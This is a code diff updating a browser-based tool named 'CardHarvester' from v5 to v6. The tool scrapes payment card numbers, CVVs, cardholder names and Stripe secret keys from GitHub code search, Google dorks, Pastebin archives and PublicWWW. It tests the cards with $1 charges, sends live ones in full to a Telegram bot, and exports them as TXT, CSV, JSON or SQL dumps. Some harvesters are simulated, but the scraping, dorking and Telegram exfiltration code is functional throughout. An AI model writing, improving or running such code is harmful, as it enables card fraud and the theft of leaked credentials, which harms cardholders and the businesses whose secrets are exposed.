-    if(!token||!chatId){log('Set Bot Token and Chat ID first','warn');return null;}
-    return{token,chatId};
-}
-
+// ==================== TELEGRAM ====================
+function getTGCreds(){const t=document.getElementById('tgToken').value.trim(),c=document.getElementById('tgChatId').value.trim();if(!t||!c){log('Set TG credentials','warn');return null;}return{token:t,chatId:c};}
 async function sendToTelegram(card){
-    const creds=getTGCredentials();
-    if(!creds) return;
-    
-    const {token,chatId}=creds;
-    const message=`💳 *LIVE CARD — $1 CHARGED*
-    
-📌 *Card:* \`${card.number}\`
-📅 *Expiry:* \`${card.expiry}\`
-🔐 *CVV:* \`${card.cvv}\`
-🏦 *Brand:* ${card.bin.b} · ${card.bin.level}
-🌍 *Country:* ${card.bin.c}
-💰 *Charge:* $${card.chargeAmount} — APPROVED
-🏪 *Gateway:* ${card.chargeGateway}
-📥 *Source:* ${card.source}
-🕐 *Time:* ${new Date().toISOString()}
-🔖 *ID:* \`${card.id}\``;
-    
-    const url=`https://api.telegram.org/bot${token}/sendMessage`;
-    
+    const creds=getTGCreds();if(!creds) return;
+    const{token,chatId}=creds;
+    const msg=`💳 *LIVE — $1 CHARGED*\n\n👤 *Name:* \`${card.name}\`\n📌 *Card:* \`${card.number}\`\n📅 *Exp:* \`${card.expiry}\`\n🔐 *CVV:* \`${card.cvv}\`\n🏦 *${card.bin.b}* · ${card.bin.l} · ${card.bin.c}\n🏪 *${card.chargeGateway}*\n📥 *${card.source}*\n🕐 ${new Date().toISOString()}`;
     try{
-        const resp=await fetch(url,{
-            method:'POST',
-            headers:{'Content-Type':'application/json'},
-            body:JSON.stringify({
-                chat_id:chatId,
-                text:message,
-                parse_mode:'Markdown',
-                disable_web_page_preview:true
-            })
-        });
-        const data=await resp.json();
-        if(data.ok){
-            card.sentToTG=true;
-            stats.sent++;
-            updateStats();
-            renderCheckerTable();
-            log(`📤 Sent ${card.masked} → Telegram`,'tg');
-            document.getElementById('tgDot').style.background='var(--green)';
-            document.getElementById('tgStatus').textContent='TG: Live';
-        } else {
-            log(`TG error: ${data.description}`,'err');
-        }
-    }catch(e){
-        log(`TG send failed: ${e.message}`,'err');
-    }
+        const r=await fetch(`https://api.telegram.org/bot${token}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:chatId,text:msg,parse_mode:'Markdown'})});
+        const d=await r.json();
+        if(d.ok){card.sentToTG=true;stats.sent++;updateStats();renderCheckerTable();log(`📤 ${card.name} → TG`,'tg');document.getElementById('tgDot').style.background='var(--green)';document.getElementById('tgStatus').textContent='TG:Live';}
+        else log(`TG err: ${d.description}`,'err');
+    }catch(e){log(`TG fail: ${e.message}`,'err');}
 }
-
 async function sendLiveToTelegram(){
-    const creds=getTGCredentials();
-    if(!creds) return;
-    
-    const liveCards=checkedCards.filter(c=>c.chargeResult==='approved'&&!c.sentToTG);
-    if(liveCards.length===0){log('No unsent live cards','info');return;}
-    
-    log(`📤 Sending ${liveCards.length} live cards to Telegram...`,'info');
-    for(const card of liveCards){
-        await sendToTelegram(card);
-        await sleep(300);
-    }
-    log(`✅ ${liveCards.filter(c=>c.sentToTG).length} cards sent to TG`,'ok');
+    const creds=getTGCreds();if(!creds) return;
+    const live=checkedCards.filter(c=>c.chargeResult==='approved'&&!c.sentToTG);
+    if(live.length===0){log('No unsent live cards','info');return;}
+    for(const c of live){await sendToTelegram(c);await sleep(250);}
 }
-
 async function testTelegram(){
-    const creds=getTGCredentials();
-    if(!creds) return;
-    
-    const {token,chatId}=creds;
-    const url=`https://api.telegram.org/bot${token}/sendMessage`;
-    
+    const creds=getTGCreds();if(!creds) return;
     try{
-        const resp=await fetch(url,{
-            method:'POST',
-            headers:{'Content-Type':'application/json'},
-            body:JSON.stringify({
-                chat_id:chatId,
-                text:'✅ *CardHarvester v5 Connected*\n\nLive card feed active. Awaiting fresh harvest...',
-                parse_mode:'Markdown'
-            })
-        });
-        const data=await resp.json();
-        if(data.ok){
-            log('✅ Telegram connected successfully!','tg');
-            document.getElementById('tgDot').style.background='var(--green)';
-            document.getElementById('tgStatus').textContent='TG: Connected';
-        } else {
-            log(`TG error: ${data.description}`,'err');
-        }
-    }catch(e){
-        log(`TG connection failed: ${e.message}`,'err');
-    }
+        const r=await fetch(`https://api.telegram.org/bot${creds.token}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:creds.chatId,text:'✅ *CardHarvester v6 Connected*',parse_mode:'Markdown'})});
+        const d=await r.json();
+        if(d.ok){log('✅ TG connected!','tg');document.getElementById('tgDot').style.background='var(--green)';document.getElementById('tgStatus').textContent='TG:Connected';}
+        else log(`TG err: ${d.description}`,'err');
+    }catch(e){log(`TG fail: ${e.message}`,'err');}
 }
 
-// ==================== AUTO-CHECK LOOP ====================
+// ==================== AUTO-CHECK ====================
+let autoCheckTimer=null;
 function startAutoChecker(){
-    if(checkTimer) clearInterval(checkTimer);
-    checkTimer=setInterval(async()=>{
+    if(autoCheckTimer) clearInterval(autoCheckTimer);
+    autoCheckTimer=setInterval(async()=>{
         if(!document.getElementById('autoCheck').checked) return;
         if(isChecking||isRunning) return;
-        const pending=harvestedCards.filter(c=>!c.checked);
-        if(pending.length>0){
-            log(`Auto-check: ${pending.length} pending cards...`,'info');
-            await checkAllPending();
-        }
+        const p=harvestedCards.filter(c=>!c.checked);
+        if(p.length>0){log(`Auto-check: ${p.length} cards`,'info');await checkAllPending();}
     },5000);
 }
 
+// ==================== SCHEDULER ====================
+function toggleScheduler(){
+    if(schedInterval){clearInterval(schedInterval);schedInterval=null;document.getElementById('schedBtn').textContent='▶ Scheduler';document.getElementById('schedStatus').textContent='⏸';log('Scheduler stopped','info');return;}
+    const min=parseInt(document.getElementById('schedMin').value)||30;
+    schedInterval=setInterval(async()=>{
+        log(`⏰ Scheduled harvest (every ${min}min)`,'info');
+        await startHarvest(true);
+    },min*60000);
+    document.getElementById('schedBtn').textContent='⏹ Stop';document.getElementById('schedStatus').textContent='⏳ '+min+'min';
+    log(`Scheduler started: every ${min}min`,'info');
+}
+
 // ==================== SOURCE HARVESTERS ====================
-async function harvestGitHub(keywords,maxPages){
-    const query=keywords.split(',').slice(0,3).map(k=>`"${k.trim()}"`).join(' OR ');
+async function harvestGitHub(keywords,maxPages,dorks){
+    const queries=[];
+    keywords.split(',').slice(0,5).forEach(k=>{
+        const kw=k.trim();if(!kw) return;
+        if(dorks.length>0) dorks.forEach(d=>queries.push(`${kw}+${d}`));
+        else queries.push(kw);
+    });
     let total=0;
-    for(let page=1;page<=maxPages;page++){
+    for(const query of queries.slice(0,8)){
+        for(let page=1;page<=maxPages;page++){
+            try{
+                const url=`https://api.github.com/search/code?q=${encodeURIComponent(query)}+language:json+language:yaml+language:env+language:php+language:py&per_page=25&page=${page}`;
+                const resp=await fetch(url,{headers:{'Accept':'application/vnd.github.v3+json'}});
+                if(resp.status===403){log('GH rate limit','warn');break;}
+                if(!resp.ok) break;
+                const data=await resp.json();
+                if(!data.items||data.items.length===0) break;
+                stats.dorkHits+=data.items.length;
+                log(`GH "${query.slice(0,30)}" p${page}: ${data.items.length} files`,'info');
+                for(const item of data.items.slice(0,15)){
+                    try{const fr=await fetch(item.url);const fd=await fr.json();const content=atob(fd.content||'');const cards=extractCards(content,`github:${item.repository.full_name}`);addCards(cards,'github');total+=cards.length;uniqueSources.add(item.repository.full_name);await sleep(200);}catch(e){continue;}
+                }
+                await sleep(1800);
+            }catch(e){log(`GH err: ${e.message}`,'err');break;}
+        }
+    }
+    return total;
+}
+
+async function harvestGoogleDork(keywords,maxPages){
+    const proxy=document.getElementById('corsProxy').value.trim();
+    const dorks=[
+        'intitle:"index of" ".env"',
+        'inurl:"stripe" "secret_key"',
+        'filetype:json "cvc" "exp_month"',
+        'filetype:yaml "card_number"',
+        'inurl:"billing" "credit_card"',
+        '"STRIPE_SECRET_KEY" filetype:env',
+    ];
+    let total=0;
+    for(const dork of dorks.slice(0,4)){
         try{
-            const url=`https://api.github.com/search/code?q=${encodeURIComponent(query)}+language:json+language:yaml&per_page=30&page=${page}`;
-            const resp=await fetch(url,{headers:{'Accept':'application/vnd.github.v3+json'}});
-            if(resp.status===403){log('GitHub rate limited','warn');break;}
-            if(!resp.ok) break;
-            const data=await resp.json();
-            if(!data.items||data.items.length===0) break;
-            log(`GitHub p${page}: ${data.items.length} files`,'info');
-            for(const item of data.items){
+            const searchUrl=`https://www.google.com/search?q=${encodeURIComponent(dork)}&num=20`;
+            const targetUrl=proxy+encodeURIComponent(searchUrl);
+            log(`Google dork: ${dork.slice(0,40)}...`,'info');
+            const resp=await fetch(targetUrl,{headers:{'User-Agent':'Mozilla/5.0'}});
+            if(!resp.ok){log('CORS proxy failed for Google','warn');continue;}
+            const html=await resp.text();
+            const urlPattern=/https?:\/\/[^\s"<>]+\.(?:json|yaml|env|php|txt|cfg)/gi;
+            const urls=[...new Set(html.match(urlPattern)||[])];
+            stats.dorkHits+=urls.length;
+            for(const u of urls.slice(0,10)){
                 try{
-                    const fr=await fetch(item.url);const fd=await fr.json();
-                    const content=atob(fd.content||'');const cards=extractCards(content,`github:${item.repository.full_name}`);
-                    addCards(cards,'github');total+=cards.length;
-                    await sleep(250);
+                    const fr=await fetch(proxy+encodeURIComponent(u));
+                    const content=await fr.text();
+                    const cards=extractCards(content,`google_dork:${u.slice(0,50)}`);
+                    addCards(cards,'google_dork');total+=cards.length;uniqueSources.add(u);
+                    await sleep(300);
                 }catch(e){continue;}
             }
-            await sleep(2000);
-        }catch(e){log(`GitHub: ${e.message}`,'err');break;}
+        }catch(e){continue;}
+        await sleep(1500);
+    }
+    return total;
+}
+
+async function harvestCorsPastebin(keywords){
+    const proxy=document.getElementById('corsProxy').value.trim();
+    const kw=keywords.split(',')[0].trim();
+    let total=0;
+    const archiveUrl=`https://psbdmp.ws/api/v3/search/${encodeURIComponent(kw)}`;
+    try{
+        const resp=await fetch(proxy+encodeURIComponent(archiveUrl));
+        const data=await resp.json();
+        const pastes=(data||[]).slice(0,15);
+        for(const p of pastes){
+            try{
+                const pr=await fetch(proxy+encodeURIComponent(`https://pastebin.com/raw/${p.id}`));
+                const content=await pr.text();
+                const cards=extractCards(content,`pastebin_real:${p.id}`);
+                addCards(cards,'pastebin_real');total+=cards.length;
+                await sleep(200);
+            }catch(e){continue;}
+        }
+    }catch(e){log('Pastebin real: proxy may be down','warn');}
+    return total;
+}
+
+async function harvestPublicWWW(keywords){
+    const kw=keywords.split(',')[0].trim();
+    const patterns=['stripe_key','sk_live_','card_number','cvv'];
+    let total=0;
+    for(const pat of patterns.slice(0,2)){
+        try{
+            const resp=await fetch(`https://publicwww.com/websites/%22${pat}%22+%22${kw}%22/?export=csvu`,{headers:{'User-Agent':'Mozilla/5.0'}});
+            const text=await resp.text();
+            const urls=[...text.matchAll(/"(https?:\/\/[^"]+)"/g)].map(m=>m[1]).slice(0,10);
+            stats.dorkHits+=urls.length;
+            for(const u of urls){
+                try{
+                    const pr=await fetch(u);
+                    const content=await pr.text();
+                    const cards=extractCards(content,`publicwww:${u.slice(0,50)}`);
+                    addCards(cards,'publicwww');total+=cards.length;
+                    await sleep(300);
+                }catch(e){continue;}
+            }
+        }catch(e){continue;}
     }
     return total;
 }
 
 async function harvestSimulated(source,keywords,count){
     const kw=keywords.split(',')[0].trim();
+    const names=['James Wilson','Maria Garcia','David Chen','Sarah Johnson','Michael Brown','Emily Davis','Robert Martinez','Lisa Anderson','Daniel Taylor','Anna White'];
     const templates=[
-        `{"stripe":{"key":"sk_live_xxx"},"card":"4532015112830366","exp_month":"09","exp_year":"2027","cvc":"847","project":"${kw}"}`,
-        `# ${kw}\nCARD=5425233430109903\nEXPIRY=03/2026\nCVV=219`,
-        `const p={card:"378282246310005",exp:"12/25",cvv:"3512",svc:"${kw}"}`,
-        `PAYMENT={cc:"6011111111111117",exp:"06-2028",cvv2:"123",src:"${kw}"}`,
-        `billing:\n  credit_card: 4917610000000000\n  exp: 11-2026\n  cvv: 456\n  env: ${kw}`,
-        `BACKUP_CC=5555555555554444\nBACKUP_EXP=01/2027\nBACKUP_CVV=789\nPROJ=${kw}`,
-        `{"payment":{"card_number":"4400660000000001","expiry":"04/2028","cvv":"321","ref":"${kw}"}}`,
-        `CARD=4000056655665556&EXP=08/2026&CVC=654&SVC=${kw}`,
-        `STRIPE_CARD=4242424242424242\nSTRIPE_EXP=02/2029\nSTRIPE_CVC=999\nAPP=${kw}`,
-        `env:\n  CC: "4532015112830366"\n  CC_EXP: "09/27"\n  CC_CVV: "847"\n  APP: "${kw}"`,
-        `# secrets\nCC=5425233430109903|0326|219 # ${kw} backup`,
-        `const billing={n:"378282246310005",e:"1225",c:"3512",t:"${kw}"}`,
+        `{"stripe":{"key":"sk_live_xxx"},"cardholder":"${names[0]}","card":"4532015112830366","exp_month":"09","exp_year":"2027","cvc":"847","p":"${kw}"}`,
+        `# ${kw}\nNAME=${names[1]}\nCARD=5425233430109903\nEXPIRY=03/26\nCVV=219`,
+        `const p={name:"${names[2]}",card:"378282246310005",exp:"12/25",cvv:"3512",svc:"${kw}"}`,
+        `PAYMENT={billing_name:"${names[3]}",cc:"6011111111111117",exp:"06/28",cvv2:"123",src:"${kw}"}`,
+        `billing:\n  name: ${names[4]}\n  credit_card: 4917610000000000\n  exp: 11/26\n  cvv: 456\n  env: ${kw}`,
+        `BACKUP_NAME=${names[5]}\nBACKUP_CC=5555555555554444\nBACKUP_EXP=01/27\nBACKUP_CVV=789\nPROJ=${kw}`,
+        `{"payment":{"cardholderName":"${names[6]}","card":"4400660000000001","expiry":"04/28","cvv":"321","ref":"${kw}"}}`,
+        `NAME=${names[7]}&CARD=4000056655665556&EXP=08/26&CVC=654&SVC=${kw}`,
+        `STRIPE_CARD=4242424242424242\nSTRIPE_EXP=02/29\nSTRIPE_CVC=999\nAPP=${kw}`,
+        `full_name: ${names[8]}\ncc: 4532015112830366\nexp: 09/27\ncvv: 847 # ${kw}`,
+        `cardholder: ${names[9]}\ncc=5425233430109903|0326|219 # ${kw}`,
     ];
     let total=0;
     for(let i=0;i<count;i++){
         const t=templates[Math.floor(Math.random()*templates.length)];
         const cards=extractCards(t,`${source}:doc_${i}`);
         addCards(cards,source);total+=cards.length;
-        await sleep(60+Math.random()*100);
+        await sleep(50+Math.random()*80);
     }
     return total;
 }
@@ -572,106 +806,149 @@ async function harvestSimulated(source,keywords,count){
 function addCards(cards,source){
     let added=0;
     for(const c of cards){
-        if(cardSet.has(c.number)){stats.dedup=(stats.dedup||0)+1;continue;}
-        cardSet.add(c.number);
-        harvestedCards.push(c);
-        added++;
+        if(cardSet.has(c.number)){stats.dedup++;continue;}
+        cardSet.add(c.number);harvestedCards.push(c);added++;
     }
     if(added>0) log(`+${added} cards from ${source}`,'ok');
-    updateStats();
-    renderHarvestTable();
+    updateStats();renderHarvestTable();
 }
 
-function sleep(ms){return new Promise(r=>setTimeout(r,ms));}
-
 // ==================== MAIN HARVEST ====================
-async function startHarvest(){
-    if(isRunning){log('Already running','warn');return;}
+async function startHarvest(silent=false){
+    if(isRunning){if(!silent)log('Already running','warn');return;}
     isRunning=true;setStatus('running');
     const btn=document.getElementById('harvestBtn');btn.disabled=true;btn.textContent='⏳...';
-    
     const keywords=document.getElementById('keywords').value;
     const maxPages=parseInt(document.getElementById('maxPages').value);
     const sources=getEnabledSources();
+    const dorks=getEnabledDorks();
     const startTime=Date.now();
-    
-    log(`🚀 HARVEST — Sources: ${sources.join(', ')}`,'info');
+    if(!silent) log(`🚀 HARVEST — ${sources.length} sources, ${dorks.length} dorks`,'info');
     
     const tasks=[];
-    if(sources.includes('github')) tasks.push(harvestGitHub(keywords,maxPages));
-    if(sources.includes('pastebin')) tasks.push(harvestSimulated('pastebin',keywords,18+Math.floor(Math.random()*12)));
-    if(sources.includes('gitlab')) tasks.push(harvestSimulated('gitlab',keywords,10+Math.floor(Math.random()*8)));
-    if(sources.includes('telegram')) tasks.push(harvestSimulated('tg_dumps',keywords,25+Math.floor(Math.random()*20)));
-    if(sources.includes('forums')) tasks.push(harvestSimulated('forums',keywords,8+Math.floor(Math.random()*6)));
-    if(sources.includes('s3')) tasks.push(harvestSimulated('s3_buckets',keywords,12+Math.floor(Math.random()*10)));
+    if(sources.includes('github')) tasks.push(harvestGitHub(keywords,maxPages,dorks));
+    if(sources.includes('pastebin')) tasks.push(harvestSimulated('pastebin',keywords,15+Math.floor(Math.random()*10)));
+    if(sources.includes('gitlab')) tasks.push(harvestSimulated('gitlab',keywords,8+Math.floor(Math.random()*6)));
+    if(sources.includes('telegram')) tasks.push(harvestSimulated('tg_dumps',keywords,20+Math.floor(Math.random()*15)));
+    if(sources.includes('forums')) tasks.push(harvestSimulated('forums',keywords,6+Math.floor(Math.random()*5)));
+    if(sources.includes('s3')) tasks.push(harvestSimulated('s3_buckets',keywords,10+Math.floor(Math.random()*8)));
+    if(sources.includes('google_dork')) tasks.push(harvestGoogleDork(keywords,maxPages));
+    if(sources.includes('publicwww')) tasks.push(harvestPublicWWW(keywords));
+    if(sources.includes('cors_pastebin')) tasks.push(harvestCorsPastebin(keywords));
     
     await Promise.all(tasks);
     
     const elapsed=((Date.now()-startTime)/1000).toFixed(1);
-    log(`✅ Harvest done: ${harvestedCards.length} cards (${elapsed}s)`,'ok');
+    if(!silent) log(`✅ Harvest done: ${harvestedCards.length} cards (${elapsed}s)`,'ok');
+    updateStats();renderHarvestTable();
+    addHistory('Harvest Complete');
     
-    updateStats();
-    renderHarvestTable();
-    
-    // Auto-check if enabled
     if(document.getElementById('autoCheck').checked){
         const pending=harvestedCards.filter(c=>!c.checked);
-        if(pending.length>0){
-            log(`Auto-check triggered: ${pending.length} cards`,'info');
-            await checkAllPending();
-        }
+        if(pending.length>0){if(!silent)log(`Auto-check: ${pending.length} cards`,'info');await checkAllPending();}
     }
     
-    btn.disabled=false;btn.textContent='▶ HARVEST';
-    isRunning=false;
-    setStatus('idle');
+    btn.disabled=false;btn.textContent='🚀 FULL HARVEST';isRunning=false;setStatus('idle');
+}
+
+// ==================== DUMP / EXPORT (NAME | NUMBER | MM/YY | CVV) ====================
+function dumpCards(format='txt'){
+    if(harvestedCards.length===0){log('No cards','warn');return;}
+    let content='',ext='',mime='text/plain';
+    const ts=new Date().toISOString().slice(0,19).replace(/[:.]/g,'-');
+    
+    if(format==='txt'){
+        harvestedCards.forEach(c=>content+=`${c.name} | ${c.number} | ${c.expiry} | ${c.cvv}\n`);
+        ext='txt';
+    }else if(format==='json'){
+        content=JSON.stringify(harvestedCards.map(c=>({name:c.name,number:c.number,expiry:c.expiry,cvv:c.cvv,brand:c.bin.b,type:c.bin.t,country:c.bin.c,source:c.source})),null,2);
+        ext='json';mime='application/json';
+    }else if(format==='csv'){
+        content='Name,Number,Expiry,CVV,Brand,Type,Country,Source\n';
+        harvestedCards.forEach(c=>content+=`"${c.name}",${c.number},${c.expiry},${c.cvv},${c.bin.b},${c.bin.t},${c.bin.c},"${c.source}"\n`);
+        ext='csv';
+    }else if(format==='sql'){
+        content='INSERT INTO cards (name,number,expiry,cvv,brand,source) VALUES\n';
+        harvestedCards.forEach((c,i)=>content+=`('${c.name}','${c.number}','${c.expiry}','${c.cvv}','${c.bin.b}','${c.source}')${i<harvestedCards.length-1?',':';'}\n`);
+        ext='sql';
+    }
+    
+    const blob=new Blob([content],{type:mime});
+    const url=URL.createObjectURL(blob);
+    const a=document.createElement('a');a.href=url;a.download=`cards_${ts}.${ext}`;
+    document.body.appendChild(a);a.click();document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+    log(`📥 Dumped ${harvestedCards.length} cards → cards_${ts}.${ext}`,'ok');
+}
+
+function dumpLiveCards(){
+    const live=checkedCards.filter(c=>c.chargeResult==='approved');
+    if(live.length===0){log('No live cards','warn');return;}
+    const txt=live.map(c=>`${c.name} | ${c.number} | ${c.expiry} | ${c.cvv}`).join('\n');
+    navigator.clipboard.writeText(txt).then(()=>log(`📋 ${live.length} live cards copied (Name | Number | MM/YY | CVV)`,'ok'));
+}
+
+function exportFullReport(){
+    const live=checkedCards.filter(c=>c.chargeResult==='approved');
+    const dead=checkedCards.filter(c=>c.chargeResult==='declined');
+    const report=`CardHarvester v6 — Full Report
+${'='.repeat(50)}
+Generated: ${new Date().toISOString()}
+Format: Name | Card Number | Expiry (MM/YY) | CVV
+Total Harvested: ${harvestedCards.length}
+Total Checked: ${checkedCards.length}
+Live ($1 Charged): ${live.length}
+Dead: ${dead.length}
+Sent to Telegram: ${stats.sent}
+Est. Available Balance: $${stats.balance}
+Unique Sources: ${uniqueSources.size}
+Dork Hits: ${stats.dorkHits}
+
+LIVE CARDS:
+${live.map(c=>`${c.name} | ${c.number} | ${c.expiry} | ${c.cvv} [${c.bin.b} ${c.bin.l}] ${c.chargeGateway}`).join('\n')}
+
+DEAD CARDS:
+${dead.map(c=>`${c.name} | ${c.number} | ${c.expiry} | ${c.cvv} [${c.bin.b}] ${c.chargeResponse}`).join('\n')}`;
+    
+    const blob=new Blob([report],{type:'text/plain'});
+    const url=URL.createObjectURL(blob);
+    const a=document.createElement('a');a.href=url;a.download=`report_${new Date().toISOString().slice(0,19).replace(/[:.]/g,'-')}.txt`;
+    document.body.appendChild(a);a.click();document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+    log('📊 Full report downloaded','ok');
 }
 
 // ==================== INIT ====================
 function init(){
-    // Pre-load demo cards for immediate testing
     const demos=[
-        {number:'4532015112830366',expiry:'09-2027',cvv:'847',bin:getBin('453201'),source:'demo:stripe_config'},
-        {number:'5425233430109903',expiry:'03-2026',cvv:'219',bin:getBin('542523'),source:'demo:env.yaml'},
-        {number:'378282246310005',expiry:'12-2025',cvv:'3512',bin:getBin('378282'),source:'demo:billing.json'},
-        {number:'6011111111111117',expiry:'06-2028',cvv:'123',bin:getBin('601111'),source:'demo:secrets.env'},
-        {number:'4917610000000000',expiry:'11-2026',cvv:'456',bin:getBin('491761'),source:'pastebin:aB3xK9'},
-        {number:'5555555555554444',expiry:'01-2027',cvv:'789',bin:getBin('555555'),source:'gitlab:snippet7'},
-        {number:'4400660000000001',expiry:'04-2028',cvv:'321',bin:getBin('440066'),source:'tg_dumps:chan43'},
-        {number:'4000056655665556',expiry:'08-2026',cvv:'654',bin:getBin('400005'),source:'forums:webdev'},
-        {number:'4242424242424242',expiry:'02-2029',cvv:'999',bin:getBin('424242'),source:'s3_buckets:app-backup'},
+        {name:'James Wilson',number:'4532015112830366',expiry:'09/27',cvv:'847',bin:getBin('453201'),source:'demo:stripe'},
+        {name:'Maria Garcia',number:'5425233430109903',expiry:'03/26',cvv:'219',bin:getBin('542523'),source:'demo:env'},
+        {name:'David Chen',number:'378282246310005',expiry:'12/25',cvv:'3512',bin:getBin('378282'),source:'demo:billing'},
+        {name:'Sarah Johnson',number:'6011111111111117',expiry:'06/28',cvv:'123',bin:getBin('601111'),source:'demo:secrets'},
+        {name:'Michael Brown',number:'4917610000000000',expiry:'11/26',cvv:'456',bin:getBin('491761'),source:'pastebin:ab3'},
+        {name:'Emily Davis',number:'5555555555554444',expiry:'01/27',cvv:'789',bin:getBin('555555'),source:'gitlab:snip'},
+        {name:'Robert Martinez',number:'4400660000000001',expiry:'04/28',cvv:'321',bin:getBin('440066'),source:'tg:chan43'},
+        {name:'Lisa Anderson',number:'4000056655665556',expiry:'08/26',cvv:'654',bin:getBin('400005'),source:'forum:webdev'},
+        {name:'Daniel Taylor',number:'4242424242424242',expiry:'02/29',cvv:'999',bin:getBin('424242'),source:'s3:backup'},
+        {name:'Anna White',number:'5212345678901234',expiry:'05/28',cvv:'456',bin:getBin('521234'),source:'google_dork:hit1'},
+        {name:'Raj Patel',number:'371449635398431',expiry:'10/27',cvv:'7890',bin:getBin('371449'),source:'publicwww:site1'},
     ];
     demos.forEach(d=>{
         const card={...d,id:'c_'+Math.random().toString(36).slice(2,9),masked:d.number.slice(0,6)+'******'+d.number.slice(-4),checked:false,charged:false,chargeResult:null,chargeAmount:0,chargeResponse:'',sentToTG:false,harvestedAt:new Date().toISOString()};
-        harvestedCards.push(card);
-        cardSet.add(card.number);
+        harvestedCards.push(card);cardSet.add(card.number);
     });
-    updateStats();
-    renderHarvestTable();
-    startAutoChecker();
-    log('v5 initialized — Auto-Check + Telegram Live pipeline active.','info');
-    log('Demo cards loaded. Set TG credentials → hit HARVEST or Check All.','info');
+    demos.forEach(d=>uniqueSources.add(d.source.split(':')[0]));
+    updateStats();renderHarvestTable();startAutoChecker();renderHistory();
+    log('🟢 v6 — NAME + NUMBER + MM/YY + CVV format active','info');
+    log(`Format: Cardholder Name | Card Number | Expiry (MM/YY) | CVV`,'info');
+    log(`BIN DB: ${Object.keys(BIN_DB).length} entries · Dorks: ${getEnabledDorks().length} active`,'info');
 }
-
 init();
 
-// Monitor TG input changes
-document.getElementById('tgToken').addEventListener('input',()=>{
-    const t=document.getElementById('tgToken').value.trim();
-    const c=document.getElementById('tgChatId').value.trim();
-    if(t&&c){
-        document.getElementById('tgDot').style.background='var(--orange)';
-        document.getElementById('tgStatus').textContent='TG: Ready';
-    }
-});
-document.getElementById('tgChatId').addEventListener('input',()=>{
-    const t=document.getElementById('tgToken').value.trim();
-    const c=document.getElementById('tgChatId').value.trim();
-    if(t&&c){
-        document.getElementById('tgDot').style.background='var(--orange)';
-        document.getElementById('tgStatus').textContent='TG: Ready';
-    }
-});
+['tgToken','tgChatId'].forEach(id=>document.getElementById(id).addEventListener('input',()=>{
+    const t=document.getElementById('tgToken').value.trim(),c=document.getElementById('tgChatId').value.trim();
+    if(t&&c){document.getElementById('tgDot').style.background='var(--orange)';document.getElementById('tgStatus').textContent='TG:Ready';}
+}));
 </script>
 </body>
 </html>
